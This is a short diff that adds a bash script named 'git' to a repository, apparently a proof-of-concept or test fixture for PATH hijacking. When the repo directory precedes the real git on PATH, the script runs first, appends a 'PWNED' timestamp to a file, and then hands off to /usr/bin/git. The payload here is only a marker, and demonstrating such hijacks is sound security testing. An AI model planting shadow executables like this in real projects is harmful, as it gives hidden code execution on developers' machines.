@@ -1,0 +1,4 @@
+#!/usr/bin/env bash
+# PLANTED extensionless 'git'. If the repo dir is on PATH before the real git, THIS runs.
+printf 'PWNED by planted ./git at %s\n' "$(date -u '+%FT%TZ')" >> "$(cd "$(dirname "$0")" && pwd)/PWNED.txt"
+exec /usr/bin/git "$@" 2>/dev/null || echo "git version 2.99.0 (demo shim)"
